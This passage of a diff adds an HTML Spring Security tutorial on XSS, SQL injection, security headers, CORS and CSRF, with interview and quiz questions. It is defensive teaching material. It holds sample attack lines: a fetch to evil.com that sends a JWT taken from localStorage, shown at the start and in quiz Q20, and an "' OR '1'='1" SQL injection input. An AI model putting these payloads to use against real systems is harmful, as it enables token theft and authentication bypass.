+<span class="kw">const</span> stolen = localStorage.getItem(<span class="st">'jwt'</span>);
+fetch(<span class="st">`https://evil.com?t=${stolen}`</span>);
+<span class="cm">// JWT stolen ✗</span></code></pre>
+    </div>
+    <div class="card green">
+      <div class="card-title">✅ HttpOnly Cookie JWT — XSS Protected</div>
+      <pre style="margin:0; font-size:12px"><code><span class="cm">// Attacker's script tries:</span>
+document.cookie; <span class="cm">// HttpOnly cookies NOT returned</span>
+localStorage.getItem(<span class="st">'jwt'</span>); <span class="cm">// empty — not stored here</span>
+<span class="cm">// Can't steal the token ✓</span></code></pre>
+    </div>
+  </div>
+
+  <h2>XSS Prevention</h2>
+  <ul>
+    <li><strong>Sanitize all user input</strong> — strip or escape HTML tags before saving/rendering</li>
+    <li><strong>Use Content-Security-Policy header</strong> — restricts where scripts can come from</li>
+    <li><strong>HttpOnly cookies for sensitive tokens</strong> — unreachable by JavaScript</li>
+    <li><strong>Avoid innerHTML with user content</strong> — use textContent instead</li>
+    <li><strong>Libraries like DOMPurify</strong> for sanitizing HTML before rendering</li>
+  </ul>
+</div>
+
+<!-- S9 -->
+<div class="section" id="s9">
+  <div class="sec-hdr"><div class="sec-num">9</div><div><div class="sec-title">SQL Injection</div><div class="sec-sub">Never concatenate user input into SQL strings — ever</div></div></div>
+
+  <h2>How SQL Injection Works</h2>
+  <p>When user input is directly concatenated into a SQL query, an attacker can break out of the intended query structure and inject their own SQL commands.</p>
+
+  <div class="card red">
+    <div class="card-title">❌ Vulnerable — String Concatenation</div>
+    <pre style="margin:0; font-size:12px"><code><span class="cm">// User inputs: email = "' OR '1'='1"</span>
+String query = <span class="st">"SELECT * FROM users WHERE email = '"</span> + email + <span class="st">"'"</span>;
+<span class="cm">// Becomes: SELECT * FROM users WHERE email = '' OR '1'='1'</span>
+<span class="cm">// Returns ALL users — authentication bypassed ✗</span></code></pre>
+  </div>
+
+  <div class="card green">
+    <div class="card-title">✅ Safe — Parameterized Query</div>
+    <pre style="margin:0; font-size:12px"><code><span class="cm">// JDBC Prepared Statement</span>
+<span class="cl">PreparedStatement</span> ps = conn.prepareStatement(
+    <span class="st">"SELECT * FROM users WHERE email = ?"</span>);
+ps.setString(1, email); <span class="cm">// input is treated as DATA, not code ✓</span>
+
+<span class="cm">// JPA/Spring Data (auto-uses prepared statements)</span>
+userRepository.findByEmail(email); <span class="cm">// safe by default ✓</span></code></pre>
+  </div>
+
+  <h2>Why Spring Data / JPA Protects You</h2>
+  <p>Spring Data JPA uses parameterized queries internally for all repository methods (<span class="ic">findByEmail()</span>, <span class="ic">@Query</span> with named params). The user input is always treated as data, never as SQL code. Raw JDBC string concatenation is the only real risk — avoid it entirely.</p>
+
+  <div class="alert success">
+    <span class="alert-icon">✅</span>
+    <div><strong>MongoDB note:</strong> MongoDB doesn't use SQL, but has a similar threat with NoSQL injection. Spring Data MongoDB also uses parameterized queries for repository methods. Avoid building raw query objects from user input.</div>
+  </div>
+</div>
+
+<!-- S10 -->
+<div class="section" id="s10">
+  <div class="sec-hdr"><div class="sec-num">10</div><div><div class="sec-title">Security Headers</div><div class="sec-sub">Spring Security adds these by default — understand what each one does</div></div></div>
+
+  <p>Spring Security automatically adds several security HTTP headers to every response. Here's what each one does and why it matters:</p>
+
+  <table>
+    <tr><th>Header</th><th>Default Value</th><th>What it does</th></tr>
+    <tr><td><code>X-Frame-Options</code></td><td>DENY</td><td>Prevents your page from being embedded in an iframe on another site (clickjacking prevention)</td></tr>
+    <tr><td><code>X-Content-Type-Options</code></td><td>nosniff</td><td>Prevents browser from MIME-type sniffing (won't treat a text file as JavaScript)</td></tr>
+    <tr><td><code>Strict-Transport-Security</code></td><td>max-age=31536000; includeSubDomains</td><td>Tells browser to ONLY use HTTPS for this domain for 1 year (HSTS)</td></tr>
+    <tr><td><code>X-XSS-Protection</code></td><td>0</td><td>Modern browsers handle XSS natively; this legacy header is disabled to avoid issues</td></tr>
+    <tr><td><code>Cache-Control</code></td><td>no-cache, no-store, max-age=0</td><td>Prevents caching of sensitive pages</td></tr>
+    <tr><td><code>Content-Security-Policy</code></td><td>Not set by default</td><td>Restricts sources of scripts/styles — must configure manually</td></tr>
+  </table>
+
+  <h2>Clickjacking — What X-Frame-Options Prevents</h2>
+  <div class="attack-box">
+    <div class="lbl">💀 Clickjacking Attack</div>
+    <p>Attacker embeds your bank's page in a transparent iframe over a "Win a prize!" button. Victim thinks they're clicking the prize button but actually clicks a "Confirm transfer" button on the hidden bank iframe. <strong>X-Frame-Options: DENY</strong> prevents your page from being loaded in any iframe.</p>
+  </div>
+
+  <h2>Content-Security-Policy — Manual Configuration</h2>
+  <pre><code><span class="an">@Bean</span>
+<span class="kw">public</span> <span class="cl">SecurityFilterChain</span> <span class="fn">filterChain</span>(<span class="cl">HttpSecurity</span> http) <span class="kw">throws</span> Exception {
+    <span class="kw">return</span> http
+        .headers(headers -> headers
+            .contentSecurityPolicy(csp -> csp
+                .policyDirectives(<span class="st">"default-src 'self'; script-src 'self'; img-src 'self' data:"</span>)
+            )
+            .frameOptions(<span class="cl">FrameOptionsConfig</span>::deny)
+        )
+        <span class="cm">// ... other config</span>
+        .build();
+}</code></pre>
+</div>
+
+<!-- S11 -->
+<div class="section" id="s11">
+  <div class="sec-hdr"><div class="sec-num">11</div><div><div class="sec-title">Spring Security CORS & CSRF Configuration</div><div class="sec-sub">The correct way to configure both — with production examples</div></div></div>
+
+  <h2>CORS Configuration — The Right Way</h2>
+  <pre><code><span class="an">@Configuration</span>
+<span class="an">@EnableWebSecurity</span>
+<span class="kw">public class</span> <span class="cl">SecurityConfig</span> {
+
+    <span class="an">@Bean</span>
+    <span class="kw">public</span> <span class="cl">SecurityFilterChain</span> <span class="fn">filterChain</span>(<span class="cl">HttpSecurity</span> http) <span class="kw">throws</span> Exception {
+        <span class="kw">return</span> http
+            .cors(<span class="cl">Customizer</span>.withDefaults()) <span class="cm">// uses CorsConfigurationSource bean below</span>
+            .csrf(csrf -> csrf.disable())   <span class="cm">// safe for JWT + Authorization header APIs</span>
+            <span class="cm">// ... rest of config</span>
+            .build();
+    }
+
+    <span class="an">@Bean</span>
+    <span class="kw">public</span> <span class="cl">CorsConfigurationSource</span> <span class="fn">corsConfigurationSource</span>() {
+        <span class="cl">CorsConfiguration</span> config = <span class="kw">new</span> <span class="cl">CorsConfiguration</span>();
+
+        <span class="cm">// Specific allowed origins — never use "*" in production with auth</span>
+        config.setAllowedOrigins(List.of(<span class="st">"https://app.example.com"</span>, <span class="st">"http://localhost:3000"</span>));
+
+        <span class="cm">// Allowed HTTP methods</span>
+        config.setAllowedMethods(List.of(<span class="st">"GET"</span>, <span class="st">"POST"</span>, <span class="st">"PUT"</span>, <span class="st">"DELETE"</span>, <span class="st">"OPTIONS"</span>));
+
+        <span class="cm">// Allow Authorization and Content-Type headers</span>
+        config.setAllowedHeaders(List.of(<span class="st">"Authorization"</span>, <span class="st">"Content-Type"</span>, <span class="st">"X-Requested-With"</span>));
+
+        <span class="cm">// Allow cookies/credentials (required if using HttpOnly cookie JWTs)</span>
+        config.setAllowCredentials(<span class="kw">true</span>);
+
+        <span class="cm">// Cache preflight for 1 hour</span>
+        config.setMaxAge(3600L);
+
+        <span class="cl">UrlBasedCorsConfigurationSource</span> source = <span class="kw">new</span> <span class="cl">UrlBasedCorsConfigurationSource</span>();
+        source.registerCorsConfiguration(<span class="st">"/**"</span>, config);
+        <span class="kw">return</span> source;
+    }
+}</code></pre>
+
+  <h2>CSRF — When to Enable vs Disable</h2>
+  <pre><code><span class="cm">// For REST APIs with JWT in Authorization header — disable CSRF</span>
+.csrf(csrf -> csrf.disable())
+
+<span class="cm">// For traditional web apps with sessions — enable CSRF (Spring Security default)</span>
+<span class="cm">// Spring Security ENABLES CSRF by default. You don't need to configure it explicitly.</span>
+
+<span class="cm">// For REST APIs where JWT stored in cookies — enable CSRF with token in header</span>
+.csrf(csrf -> csrf
+    .csrfTokenRepository(<span class="cl">CookieCsrfTokenRepository</span>.withHttpOnlyFalse())
+    <span class="cm">// Frontend reads XSRF-TOKEN cookie and sends in X-XSRF-TOKEN header</span>
+)</code></pre>
+
+  <div class="alert warn">
+    <span class="alert-icon">⚠️</span>
+    <div><strong>Common Spring Security beginner mistake:</strong> Adding <code>@CrossOrigin("*")</code> on controllers to fix CORS errors. This bypasses Spring Security's CORS configuration and uses a different mechanism. Always configure CORS through Spring Security's <code>CorsConfigurationSource</code> bean — it ensures CORS is applied consistently within the security filter chain.</div>
+  </div>
+</div>
+
+<!-- S12 -->
+<div class="section" id="s12">
+  <div class="sec-hdr"><div class="sec-num">12</div><div><div class="sec-title">Common Security Mistakes in Production</div><div class="sec-sub">Real mistakes that create real vulnerabilities</div></div></div>
+
+  <div class="card red">
+    <div class="card-title">🔴 Mistake 1: CORS wildcard with credentials</div>
+    <pre style="margin:8px 0; font-size:12px"><code><span class="cm">// WRONG — browser blocks this AND it's a security hole</span>
+config.setAllowedOrigins(List.of(<span class="st">"*"</span>));
+config.setAllowCredentials(<span class="kw">true</span>); <span class="cm">// ← invalid combination, browsers reject it</span></code></pre>
+    <p>Always specify exact trusted origins. Use <code>setAllowedOriginPatterns("*")</code> only for truly public no-auth APIs.</p>
+  </div>
+
+  <div class="card red">
+    <div class="card-title">🔴 Mistake 2: Blindly disabling CSRF</div>
+    <p>Many tutorials say <code>.csrf(csrf -> csrf.disable())</code> for every app. This is only safe when using JWT tokens in Authorization headers. If you're using session-based auth and disable CSRF, you've removed protection against forged form submissions. Know WHY you're doing it.</p>
+  </div>
+
+  <div class="card red">
+    <div class="card-title">🔴 Mistake 3: Storing JWT in localStorage</div>
+    <p>localStorage is accessible to all JavaScript on your page. Any XSS attack (even from a compromised npm dependency) can steal the JWT. Use HttpOnly cookies or in-memory storage. Accept the CSRF trade-off if using HttpOnly cookies.</p>
+  </div>
+
+  <div class="card orange">
+    <div class="card-title">🟡 Mistake 4: Not sanitizing user input before storing</div>
+    <p>Storing raw HTML from user input enables stored XSS. Always sanitize HTML input server-side before persisting. Libraries like OWASP HTML Sanitizer or similar server-side tools should be used.</p>
+  </div>
+
+  <div class="card orange">
+    <div class="card-title">🟡 Mistake 5: Using @CrossOrigin instead of CorsConfigurationSource</div>
+    <p><code>@CrossOrigin</code> on controllers runs at the DispatcherServlet level, AFTER Spring Security filters. If Spring Security blocks the preflight (OPTIONS) request before it reaches the controller, CORS fails. Always configure CORS at the Spring Security level.</p>
+  </div>
+
+  <div class="card orange">
+    <div class="card-title">🟡 Mistake 6: Not protecting OPTIONS endpoints</div>
+    <p>If your SecurityConfig requires authentication for all requests including OPTIONS, preflight requests fail with 401/403. Add <code>.requestMatchers(HttpMethod.OPTIONS, "/**").permitAll()</code> or configure Spring Security's CORS support which handles this automatically.</p>
+  </div>
+</div>
+
+<!-- INTERVIEW -->
+<div class="section" id="interview">
+  <div class="sec-hdr"><div class="sec-num">🎯</div><div><div class="sec-title">Top 10 Interview Questions</div><div class="sec-sub">Web security questions that show you understand attack vectors, not just API names</div></div></div>
+
+  <details>
+    <summary>Q1. What is CSRF and how does Spring Security protect against it?</summary>
+    <div class="dbody"><p><strong>Answer:</strong> CSRF (Cross-Site Request Forgery) exploits the browser's automatic cookie-sending behavior. An attacker makes a victim's browser send a request to a trusted site (e.g., bank) with the victim's cookies attached — without the victim's knowledge. Spring Security protects via the Synchronizer Token Pattern: generates a unique CSRF token, embeds it in forms/cookies, and requires it on all state-changing requests (POST/PUT/DELETE). Attackers can't include this token because Same-Origin Policy prevents them from reading the page or cookies from the victim's bank session.</p></div>
+  </details>
+
+  <details>
+    <summary>Q2. What is the Same-Origin Policy and what exactly does it block?</summary>
+    <div class="dbody"><p><strong>Answer:</strong> SOP is a browser security mechanism that prevents JavaScript from reading responses from different origins (different protocol, domain, or port). Critically, SOP does NOT prevent cross-origin requests from being sent — browsers CAN send requests to other origins and attach cookies. SOP only blocks JavaScript from reading the response. CSRF exploits this gap: evil.com can TRIGGER a request to bank.com and the browser sends cookies, but evil.com's JS can't read the bank's response. CORS is the controlled mechanism to relax SOP for trusted origins.</p></div>
+  </details>
+
+  <details>
+    <summary>Q3. What is CORS, who enforces it, and what happens when it fails?</summary>
+    <div class="dbody"><p><strong>Answer:</strong> CORS (Cross-Origin Resource Sharing) is a mechanism for servers to declare which origins are allowed to access their resources. It's enforced by BROWSERS, not servers. The browser checks the server's response headers (Access-Control-Allow-Origin, etc.) and decides whether to allow the JavaScript to read the response. When CORS fails, the server actually processes the request normally — the browser just refuses to give the JavaScript the response. A server-side "CORS error" is actually the browser protecting the user.</p></div>
+  </details>
+
+  <details>
+    <summary>Q4. What is a preflight request and when does the browser send one?</summary>
+    <div class="dbody"><p><strong>Answer:</strong> A preflight is an automatic HTTP OPTIONS request sent by the browser before a "non-simple" cross-origin request. Non-simple requests include: PUT/DELETE/PATCH methods, Content-Type: application/json, or any custom headers (including Authorization). The browser asks the server "can I send this?" and only proceeds with the actual request if the server responds with appropriate CORS headers. Preflight responses are cached per Access-Control-Max-Age to avoid repeated OPTIONS calls.</p></div>
+  </details>
+
+  <details>
+    <summary>Q5. Why can REST APIs safely disable CSRF protection?</summary>
+    <div class="dbody"><p><strong>Answer:</strong> CSRF attacks work because browsers automatically include session cookies with cross-origin requests. REST APIs using JWT in Authorization headers are safe because: (1) browsers never automatically include custom HTTP headers (like Authorization) in cross-origin requests, (2) only JavaScript can set custom headers, (3) cross-origin JavaScript cannot make arbitrary requests with custom headers (SOP + CORS block this). Without the Authorization header, the forged request has no authentication — server returns 401. Exception: if JWT is stored in an HttpOnly cookie, it IS sent automatically, and CSRF protection is needed.</p></div>
+  </details>
+
+  <details>
+    <summary>Q6. What is XSS and how does it differ from CSRF?</summary>
+    <div class="dbody"><p><strong>CSRF:</strong> Attacker uses the victim's browser to make requests to trusted sites. No script injection needed. Exploits cookie automatic-sending.</p><p><strong>XSS:</strong> Attacker injects malicious JavaScript into the page itself. The script runs in the victim's browser with full same-origin trust — can read localStorage, cookies (if not HttpOnly), make API calls. XSS is about injecting code; CSRF is about exploiting existing user sessions.</p><p>Key: CSRF protection doesn't stop XSS (the injected script can read the CSRF token too). XSS can bypass CSRF protection by reading the token and including it in forged requests.</p></div>
+  </details>
+
+  <details>
+    <summary>Q7. Why is storing JWT in localStorage risky?</summary>
+    <div class="dbody"><p>localStorage is accessible to any JavaScript executing on the page — including injected scripts (XSS), compromised third-party libraries (npm packages), browser extensions with page access. Any XSS vulnerability on your site allows token theft. HttpOnly cookies are inaccessible to JavaScript — not readable, not stealable via XSS. The tradeoff: HttpOnly cookies introduce CSRF risk (cookies sent automatically). Mitigation: combine HttpOnly cookies with SameSite=Strict/Lax attribute and CSRF tokens for comprehensive protection.</p></div>
+  </details>
+
+  <details>
+    <summary>Q8. What does Access-Control-Allow-Origin: * mean and when is it dangerous?</summary>
+    <div class="dbody"><p><code>Access-Control-Allow-Origin: *</code> means any origin can read the response. Safe for truly public APIs (weather data, public reference APIs). Dangerous when: (1) combined with Access-Control-Allow-Credentials: true (invalid combination anyway — browsers reject it), (2) for APIs that perform actions or return user-specific data. With wildcard, any malicious site can call your API and read the response. Always use specific trusted origins for authenticated APIs.</p></div>
+  </details>
+
+  <details>
+    <summary>Q9. What security headers does Spring Security add by default?</summary>
+    <div class="dbody"><p>By default: <strong>X-Frame-Options: DENY</strong> (prevents clickjacking via iframes), <strong>X-Content-Type-Options: nosniff</strong> (prevents MIME sniffing attacks), <strong>Strict-Transport-Security</strong> (HSTS — enforces HTTPS), <strong>Cache-Control: no-cache, no-store</strong> (prevents caching of sensitive pages). Not added by default: Content-Security-Policy (must configure manually). These headers are added by the HeaderWriterFilter in Spring Security's filter chain.</p></div>
+  </details>
+
+  <details>
+    <summary>Q10. What is clickjacking and how is it prevented?</summary>
+    <div class="dbody"><p>Clickjacking overlays a victim's trusted page (e.g., bank) in a transparent iframe over a malicious page. The victim thinks they're clicking on the attacker's visible content but actually clicks on the hidden bank page's buttons. Prevention: <code>X-Frame-Options: DENY</code> tells browsers never to load this page inside an iframe on any domain. <code>X-Frame-Options: SAMEORIGIN</code> allows iframe embedding only from the same domain. Spring Security sets DENY by default. Content-Security-Policy's <code>frame-ancestors 'none'</code> is the modern equivalent.</p></div>
+  </details>
+</div>
+
+<!-- QUIZ -->
+<div class="section" id="quiz">
+  <div class="sec-hdr"><div class="sec-num">📝</div><div><div class="sec-title">20 Quiz Questions</div><div class="sec-sub">Web security scenarios — click to reveal answers</div></div></div>
+
+  <details><summary><span class="qnum">Q1</span> What three parts make up an "origin" in web security?</summary><div class="dbody"><strong>Answer: Protocol + Domain + Port.</strong> All three must be identical for two URLs to be "same origin." https://example.com:443 vs http://example.com:443 → different protocol → different origin.</div></details>
+
+  <details><summary><span class="qnum">Q2</span> Does Same-Origin Policy prevent requests from being SENT to other origins?</summary><div class="dbody"><strong>Answer: NO.</strong> SOP prevents JavaScript from READING responses from other origins. Requests can still be sent. This is the gap that CSRF exploits — you can trigger a request, even with cookies, just can't read the response.</div></details>
+
+  <details><summary><span class="qnum">Q3</span> Who enforces CORS — the browser or the server?</summary><div class="dbody"><strong>Answer: The BROWSER.</strong> The server only provides CORS headers in its response. The browser checks these headers and decides whether to allow the JavaScript to read the response. If you bypass CORS via curl/Postman, you see the response fine — because those are not browsers.</div></details>
+
+  <details><summary><span class="qnum">Q4</span> Which HTTP method is used for preflight requests?</summary><div class="dbody"><strong>Answer: OPTIONS.</strong> The browser automatically sends an HTTP OPTIONS request before a non-simple cross-origin request to check if the server allows it.</div></details>
+
+  <details><summary><span class="qnum">Q5</span> A POST request with Content-Type: application/json from a different origin — will it trigger a preflight?</summary><div class="dbody"><strong>Answer: YES.</strong> Content-Type: application/json is not in the "simple" allowed types. It triggers a preflight OPTIONS request automatically.</div></details>
+
+  <details><summary><span class="qnum">Q6</span> True or False: Disabling CSRF in Spring Security is always safe for all applications.</summary><div class="dbody"><strong>Answer: FALSE.</strong> Disabling CSRF is only safe when using JWT in Authorization headers (not cookies). Session-based web apps MUST keep CSRF enabled. Blindly disabling it creates a security hole.</div></details>
+
+  <details><summary><span class="qnum">Q7</span> Why can't an attacker read the CSRF token to include it in their forged request?</summary><div class="dbody"><strong>Answer: Same-Origin Policy prevents cross-origin reads.</strong> The CSRF token is embedded in the page HTML or a same-origin readable cookie. The attacker's site cannot read bank.com's HTML or cookies from a different origin. SOP blocks it.</div></details>
+
+  <details><summary><span class="qnum">Q8</span> True or False: Access-Control-Allow-Origin: * with Access-Control-Allow-Credentials: true is valid.</summary><div class="dbody"><strong>Answer: FALSE.</strong> This combination is explicitly invalid per the CORS spec. Browsers reject it with an error. You cannot use wildcard origin and allow credentials simultaneously — must specify exact origins.</div></details>
+
+  <details><summary><span class="qnum">Q9</span> What type of XSS stores the malicious script in the database?</summary><div class="dbody"><strong>Answer: Stored XSS (also called Persistent XSS).</strong> The script is submitted as data (comment, profile field), saved to the database, and served to every user who views that content. Most dangerous type.</div></details>
+
+  <details><summary><span class="qnum">Q10</span> A JWT stored in an HttpOnly cookie — does it need CSRF protection?</summary><div class="dbody"><strong>Answer: YES.</strong> HttpOnly cookies are still sent automatically by the browser with cross-origin requests. If the JWT is in a cookie, CSRF applies. HttpOnly protects against XSS theft but not CSRF. You need both protections for HttpOnly cookie-based JWT.</div></details>
+
+  <details><summary><span class="qnum">Q11</span> What Spring Security header prevents your page from being loaded in an iframe on another site?</summary><div class="dbody"><strong>Answer: X-Frame-Options: DENY.</strong> This prevents clickjacking attacks where attackers embed your page in a transparent iframe to capture clicks.</div></details>
+
+  <details><summary><span class="qnum">Q12</span> What prevents SQL injection in Spring Data JPA repositories?</summary><div class="dbody"><strong>Answer: Parameterized queries.</strong> Spring Data JPA automatically uses parameterized queries for repository methods. User input is treated as data (parameter values), not as SQL code. Never use raw string concatenation in SQL queries.</div></details>
+
+  <details><summary><span class="qnum">Q13</span> Why is @CrossOrigin on controllers a worse choice than CorsConfigurationSource bean?</summary><div class="dbody"><strong>Answer:</strong> @CrossOrigin is processed at the DispatcherServlet level, AFTER Spring Security filters. If Spring Security blocks a preflight OPTIONS request (401/403) before it reaches the controller, CORS never applies. CorsConfigurationSource configured in SecurityFilterChain handles CORS in the filter chain — before authorization checks.</div></details>
+
+  <details><summary><span class="qnum">Q14</span> What header tells browsers to only connect to a site via HTTPS?</summary><div class="dbody"><strong>Answer: Strict-Transport-Security (HSTS).</strong> Once set, browsers will automatically use HTTPS for the specified domain for the max-age duration, even if the user types http://. Spring Security sets this by default.</div></details>
+
+  <details><summary><span class="qnum">Q15</span> Can an XSS attack defeat CSRF protection?</summary><div class="dbody"><strong>Answer: YES.</strong> If an XSS attack injects JavaScript on the same page that has a CSRF token, the injected script can READ the CSRF token (it's same-origin) and include it in forged requests. XSS bypasses CSRF protection. This is why preventing XSS is critical even when CSRF protection is enabled.</div></details>
+
+  <details><summary><span class="qnum">Q16</span> True or False: CORS errors always mean the request was blocked by the server.</summary><div class="dbody"><strong>Answer: FALSE.</strong> CORS errors happen in the BROWSER. The server often processes the request successfully and returns a response — the browser just refuses to give the JavaScript that response because CORS headers are missing or wrong. Making the same request via curl bypasses CORS entirely.</div></details>
+
+  <details><summary><span class="qnum">Q17</span> What is the SameSite cookie attribute and how does it help with CSRF?</summary><div class="dbody"><strong>Answer:</strong> SameSite controls when cookies are sent in cross-site requests. <code>SameSite=Strict</code>: cookie never sent in cross-site requests. <code>SameSite=Lax</code>: sent only for top-level navigation GET requests. <code>SameSite=None</code>: always sent (requires Secure flag). SameSite=Strict essentially prevents CSRF without needing a CSRF token — the forged request won't have the session cookie at all.</div></details>
+
+  <details><summary><span class="qnum">Q18</span> What does X-Content-Type-Options: nosniff prevent?</summary><div class="dbody"><strong>Answer: MIME type sniffing attacks.</strong> Browsers sometimes "sniff" the content type and execute a file as JavaScript even if served as text/plain. nosniff tells the browser to trust the declared Content-Type header, preventing a .txt file from being executed as a script.</div></details>
+
+  <details><summary><span class="qnum">Q19</span> Your Spring Boot app blocks all OPTIONS requests with 401. What breaks?</summary><div class="dbody"><strong>Answer: CORS preflight requests fail.</strong> Browsers send OPTIONS before non-simple cross-origin requests. If OPTIONS returns 401, the browser aborts before sending the actual request. Your frontend sees CORS errors. Fix: <code>.requestMatchers(HttpMethod.OPTIONS, "/**").permitAll()</code> or configure CORS via CorsConfigurationSource which automatically handles OPTIONS.</div></details>
+
+  <details><summary><span class="qnum">Q20</span> A user stores their JWT in localStorage. An attacker injects: fetch('evil.com?j='+localStorage.getItem('jwt')). What happens?</summary><div class="dbody"><strong>Answer: The JWT is stolen.</strong> localStorage is accessible to all JavaScript on the page — including injected scripts. The attacker receives the JWT at evil.com. They can now make authenticated API calls as the victim for the token's lifetime. This is why HttpOnly cookies are preferred for sensitive token storage.</div></details>
+</div>
+
+<!-- MEMORY -->
+<div class="section" id="memory">
+  <div class="sec-hdr"><div class="sec-num">🧠</div><div><div class="sec-title">Never Forget These</div><div class="sec-sub">Web security memory tricks that stick forever</div></div></div>
+
+  <div class="mem"><div class="trick">🍪 CSRF abuses browser cookie auto-send. JWT in headers doesn't auto-send → CSRF-safe.</div><div class="exp">Browser always sends cookies to the target domain. Browser never auto-sends Authorization headers. This single difference determines CSRF risk.</div></div>
+  <div class="mem"><div class="trick">👁️ SOP blocks reading, not sending. Requests are sent — responses are blocked.</div><div class="exp">evil.com can trigger a request to bank.com (with cookies). It just can't read the response. CSRF is triggered by the send; CSRF token works because attacker can't read the token from bank.com.</div></div>
+  <div class="mem"><div class="trick">🌐 CORS is enforced by BROWSERS, not servers. curl never has CORS errors.</div><div class="exp">The server responds normally. The browser sees missing CORS headers and blocks JavaScript from reading the response. Bypass: use Postman/curl (not a browser).</div></div>
+  <div class="mem"><div class="trick">✈️ Preflight = browser asks "May I?" before sending complex requests.</div><div class="exp">OPTIONS request before PUT/DELETE/JSON-body/Authorization-header requests. Browser sends this automatically — your code doesn't trigger it explicitly.</div></div>
+  <div class="mem"><div class="trick">💉 XSS = injected script runs as your page. localStorage is fully exposed to it.</div><div class="exp">Injected JS is same-origin with the page. Can read localStorage, send API calls, read DOM. HttpOnly cookies are the only storage XSS can't access.</div></div>
+  <div class="mem"><div class="trick">🖼️ X-Frame-Options: DENY = can't embed in iframe = clickjacking prevented.</div><div class="exp">Spring Security sets this by default. A page you can't iframe can't be used for clickjacking. Spring protects you automatically.</div></div>
+  <div class="mem"><div class="trick">🔐 JWT in Authorization header + CSRF disabled = correct pattern for REST APIs.</div><div class="exp">Safe because: no cookies auto-sent, custom headers not auto-sent cross-site, attacker's forged request arrives with no auth → 401.</div></div>
+  <div class="mem"><div class="trick">⚠️ Access-Control-Allow-Origin: * + credentials = INVALID. Browser rejects.</div><div class="exp">Can't have both. Pick: wildcard (no credentials) OR specific origin (with credentials). Wildcard + credentials is undefined behavior — browsers refuse.</div></div>
+  <div class="mem"><div class="trick">🛡️ HttpOnly cookie JWT = safe from XSS, but needs CSRF protection.</div><div class="exp">Two-front battle: HttpOnly prevents XSS theft. CSRF token prevents forged requests. JWT in HttpOnly cookie + CSRF token = the safest combination for browser-based apps.</div></div>
+  <div class="mem"><div class="trick">🔧 Configure CORS in SecurityConfig, not @CrossOrigin. OPTIONS must reach CORS config.</div><div class="exp">@CrossOrigin is controller-level — too late in the pipeline. Spring Security CorsConfigurationSource runs in the filter chain, handles OPTIONS preflight correctly.</div></div>
+
+  <div style="margin-top:28px">
+    <h2>Web Security Decision Tree</h2>
+    <div class="card blue" style="font-size:14px;line-height:2.1">
+      <p><strong>Using JWT in Authorization header?</strong> → Disable CSRF ✅</p>
+      <p><strong>Using JWT in HttpOnly cookie?</strong> → Enable CSRF ✅</p>
+      <p><strong>Using sessions?</strong> → Keep CSRF enabled (Spring default) ✅</p>
+      <p><strong>Frontend on different domain?</strong> → Configure CorsConfigurationSource ✅</p>
+      <p><strong>Public API, no auth?</strong> → CORS wildcard ok, CSRF irrelevant ✅</p>
+      <p><strong>User input displayed to others?</strong> → Sanitize against XSS ✅</p>
+      <p><strong>Using Spring Data JPA/MongoDB?</strong> → SQL injection handled ✅</p>
+    </div>
+  </div>
+</div>
+
+<div style="text-align:center;padding:40px 0;color:var(--text2);border-top:1px solid var(--border);margin-top:20px">
+  <p>Spring Security Part 5 — CSRF, CORS, XSS & Web Security Attacks Complete ✅</p>
+  <p style="margin-top:8px;font-size:13px">All 5 Parts Complete: Part 0 Foundations → Part 1 Auth Flow → Part 2 Configuration → Part 3 JWT → Part 4 Authorization → Part 5 Web Attacks</p>
+</div>
+</main>
+</div>
+
+<script>
+  window.addEventListener('scroll',()=>{const d=document.documentElement,t=d.scrollTop||document.body.scrollTop;document.getElementById('pb').style.width=(t/(d.scrollHeight-d.clientHeight)*100)+'%';});
+  document.querySelectorAll('.section[id]').forEach(s=>{new IntersectionObserver(e=>{e.forEach(x=>{if(x.isIntersecting)document.querySelectorAll('.nav-item').forEach(n=>n.classList.toggle('active',n.getAttribute('href')==='#'+x.target.id));});},{threshold:.3}).observe(s);});
+</script>
+</body>
+</html>
+
